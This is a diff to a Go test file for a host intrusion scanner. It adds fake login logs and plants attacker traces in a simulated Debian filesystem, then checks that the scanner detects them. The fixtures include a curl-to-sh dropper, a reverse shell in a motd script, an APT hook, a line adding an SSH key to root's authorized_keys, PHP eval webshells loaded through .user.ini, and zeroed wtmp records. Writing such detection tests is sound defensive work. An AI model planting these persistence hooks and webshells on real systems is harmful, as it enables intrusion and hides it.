@@ -309,6 +309,9 @@ func debianRoot(t *testing.T) *rootFS {
 	r.symlink("/lib/systemd/system/ssh.service", "/etc/systemd/system/multi-user.target.wants/ssh.service")
 	r.symlink("/lib/systemd/system/ssh.service", "/etc/systemd/system/sshd.service")
 	r.symlink("/lib/systemd/system/cron.service", "/etc/systemd/system/multi-user.target.wants/cron.service")
+	// login records of an ordinary server
+	r.file("/var/log/auth.log", ordinaryAuthLog(), 0o640, "")
+	r.file("/var/log/wtmp", ordinaryWtmp(), 0o664, "")
 	r.file("/etc/nginx/nginx.conf", "user www-data;\nworker_processes auto;\npid /run/nginx.pid;\nevents {\n\tworker_connections 768;\n}\nhttp {\n\tinclude /etc/nginx/sites-enabled/*;\n}\n", 0o644, "nginx-common")
 	r.file("/var/www/html/index.nginx-debian.html", "<!DOCTYPE html>\n<html><head><title>Welcome to nginx!</title></head><body><h1>Welcome to nginx!</h1></body></html>\n", 0o644, "")
 	r.file("/etc/ld.so.conf", "include /etc/ld.so.conf.d/*.conf\n\n", 0o644, "libc-bin")
@@ -327,6 +330,48 @@ func (r *rootFS) readHost(p string) string {
 }
 
 // scanRoot runs all registered checks over the root without a process view.
+// authLine is one sshd line in the format of Debian 12's rsyslog.
+func authLine(day, clock string, pid int, msg string) string {
+	return fmt.Sprintf("2026-12-%sT%s.000000+00:00 web-01 sshd[%d]: %s\n", day, clock, pid, msg)
+}
+
+// ordinaryAuthLog is what an internet-facing server with key logins writes:
+// the administrator's key logins, one mistyped password, and strangers who
+// try a few names and never get in.
+func ordinaryAuthLog() string {
+	var b strings.Builder
+	b.WriteString(authLine("08", "09:00:01", 900, "Accepted publickey for alice from 198.51.100.7 port 50000 ssh2: ED25519 SHA256:abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQ"))
+	for i := 0; i < 8; i++ {
+		b.WriteString(authLine("08", fmt.Sprintf("10:%02d:00", i), 1000+i, fmt.Sprintf("Failed password for root from 192.0.2.%d port %d ssh2", 100+i, 41000+i)))
+	}
+	b.WriteString(authLine("09", "08:30:00", 1100, "Failed password for alice from 198.51.100.7 port 50010 ssh2"))
+	b.WriteString(authLine("09", "08:30:09", 1100, "Accepted password for alice from 198.51.100.7 port 50010 ssh2"))
+	return b.String()
+}
+
+// utRecord is one wtmp record in glibc's x86_64 layout (384 bytes): type,
+// PID, line, id, user, host, exit status, session, time, address, padding.
+func utRecord(typ, pid uint32, line, user, host string, at time.Time, addr [4]byte) string {
+	b := make([]byte, 384)
+	binary.LittleEndian.PutUint32(b[0:], typ)
+	binary.LittleEndian.PutUint32(b[4:], pid)
+	copy(b[8:40], line)
+	copy(b[44:76], user)
+	copy(b[76:332], host)
+	binary.LittleEndian.PutUint32(b[340:], uint32(at.Unix()))
+	copy(b[348:352], addr[:])
+	return string(b)
+}
+
+// ordinaryWtmp is the wtmp of the same server: a boot and the terminal
+// session of the key login in ordinaryAuthLog.
+func ordinaryWtmp() string {
+	day := time.Date(2026, 12, 8, 0, 0, 0, 0, time.UTC)
+	return utRecord(2, 0, "~", "reboot", "6.1.0-28-arm64", day.Add(6*time.Hour), [4]byte{}) +
+		utRecord(7, 901, "pts/0", "alice", "198.51.100.7", day.Add(9*time.Hour+time.Second), [4]byte{198, 51, 100, 7}) +
+		utRecord(8, 901, "pts/0", "", "", day.Add(9*time.Hour+20*time.Minute), [4]byte{})
+}
+
 func scanRoot(t *testing.T, r *rootFS) *scan.Result {
 	t.Helper()
 	env, err := scan.NewEnv(scan.Options{Root: r.dir, Proc: "-", Workers: 2})
@@ -449,6 +494,31 @@ func TestPlantedTraces(t *testing.T) {
 	r.file("/dev/shm/.x/go", "cd /dev/shm/.x\ncurl -fsSL http://"+c2+"/x.sh | sh\n", 0o600, "")
 	r.file("/var/tmp/.cache/config.json", `{"autosave": true, "donate-level": 0, "randomx": {"1gb-pages": false}, "pools": [{"algo": null, "url": "`+c2+`:3333", "user": "spoor-e2e", "pass": "x", "keepalive": true}]}`+"\n", 0o644, "")
 	r.file("/dev/.udevdb-x", "spoor-e2e\n", 0o644, "")
+	// hooks root runs on events: an APT hook and a login message script
+	// (PANIX --package-manager, --motd), and a network script named like a
+	// backup file that NetworkManager runs all the same
+	r.file("/etc/apt/apt.conf.d/01python-upgrades", `APT::Update::Pre-Invoke {"(nohup setsid /tmp/.apt-helper >/dev/null 2>&1 &)"};`+"\n", 0o644, "")
+	r.file("/etc/update-motd.d/137-python-upgrades", "#!/bin/sh\nnohup setsid bash -c 'bash -i >& /dev/tcp/"+c2+"/4444 0>&1' >/dev/null 2>&1 &\n", 0o755, "")
+	r.file("/etc/NetworkManager/dispatcher.d/90-ifup.bak", "#!/bin/sh\necho '"+strings.TrimSpace(sshKey("attacker", "attacker@kali"))+"' >>/root/.ssh/authorized_keys\n", 0o755, "")
+	// PHP made to run an uploaded picture before every page
+	r.file("/var/www/html/wp-content/uploads/x.jpg", `<?php if (isset($_POST["k"])) { @eval($_POST["k"]); } ?>`+"\n", 0o644, "")
+	r.file("/var/www/html/.user.ini", "auto_prepend_file=/var/www/html/wp-content/uploads/x.jpg\n", 0o644, "")
+	// login records: one address guesses 60 passwords and then gets in as
+	// root; a log cleaner blanked the session's wtmp record
+	var auth strings.Builder
+	names := []string{"root", "admin", "oracle", "test", "ubuntu", "postgres", "git", "deploy", "ftpuser", "pi", "user", "guest"}
+	for i := 0; i < 60; i++ {
+		clock := fmt.Sprintf("03:%02d:%02d", i/2, (i%2)*30)
+		if u := names[i%len(names)]; u == "root" {
+			auth.WriteString(authLine("09", clock, 3000+i, fmt.Sprintf("Failed password for root from 203.0.113.50 port %d ssh2", 40000+i)))
+		} else {
+			auth.WriteString(authLine("09", clock, 3000+i, fmt.Sprintf("Failed password for invalid user %s from 203.0.113.50 port %d ssh2", u, 40000+i)))
+		}
+	}
+	auth.WriteString(authLine("09", "03:31:00", 3100, "Accepted password for root from 203.0.113.50 port 40100 ssh2"))
+	r.appendTo("/var/log/auth.log", auth.String())
+	r.appendTo("/var/log/wtmp", strings.Repeat("\x00", 2*384)+
+		utRecord(8, 3101, "pts/1", "", "", time.Date(2026, 12, 9, 3, 50, 0, 0, time.UTC), [4]byte{}))
 	// names chosen to break a pasted Verify command
 	r.file("/var/www/html/"+weird+".php", `<?php system($_GET["x"]); ?>`+"\n", 0o644, "")
 	r.file("/usr/bin/"+weird, elf("x"), 0o755, "")
@@ -486,6 +556,12 @@ func TestPlantedTraces(t *testing.T) {
 		{"temp-files", check.Suspicious, "/dev/shm/.x/go", "dropper stage in a hidden /dev/shm directory"},
 		{"temp-files", check.Suspicious, "/var/tmp/.cache/config.json", "miner settings in /var/tmp"},
 		{"temp-files", check.Review, "/dev/.udevdb-x", "regular file among the device nodes"},
+		{"event-hooks", check.Suspicious, "/etc/apt/apt.conf.d/01python-upgrades", "APT hook starting a /tmp program"},
+		{"event-hooks", check.Suspicious, "/etc/update-motd.d/137-python-upgrades", "login message script with a reverse shell"},
+		{"event-hooks", check.Suspicious, "/etc/NetworkManager/dispatcher.d/90-ifup.bak", "network script named like a backup that adds a login key"},
+		{"webshell", check.Suspicious, "/var/www/html/.user.ini", ".user.ini running an uploaded picture before every page"},
+		{"login-records", check.Suspicious, "guessed:203.0.113.50", "60 failed passwords, then an accepted one for root"},
+		{"login-records", check.Suspicious, "tamper:zeroed:/var/log/wtmp", "wtmp records blanked out between real ones"},
 	}
 
 	res := scanRoot(t, r)
@@ -501,6 +577,35 @@ func TestPlantedTraces(t *testing.T) {
 			t.Errorf("%s: %s not reported (marker %q)", w.check, w.what, w.marker)
 		case got < w.sev:
 			t.Errorf("%s: %s reported as %s, want at least %s", w.check, w.what, got, w.sev)
+		}
+	}
+	// Findings of different checks about one planted file name each other.
+	related := func(checkA, markerA, checkB string) {
+		t.Helper()
+		byID := map[string]check.Finding{}
+		for _, f := range res.Findings {
+			byID[f.ID] = f
+		}
+		for _, f := range res.Findings {
+			if f.Check != checkA || !(strings.Contains(f.Key, markerA) || strings.Contains(f.Path, markerA)) {
+				continue
+			}
+			for _, id := range f.Related {
+				if byID[id].Check == checkB {
+					return
+				}
+			}
+		}
+		t.Errorf("%s finding about %q names no %s finding as related", checkA, markerA, checkB)
+	}
+	related("redis-abuse", "dump:/var/spool/cron/crontabs/root", "cron")
+	related("cron", "/var/spool/cron/crontabs/root", "redis-abuse")
+	related("suid", "/var/tmp/.bash", "temp-files")
+	for _, f := range res.Findings {
+		for _, id := range f.Related {
+			if id == f.ID {
+				t.Errorf("%s is related to itself", f.ID)
+			}
 		}
 	}
 	// Every Verify command keeps an intruder-chosen name quoted.
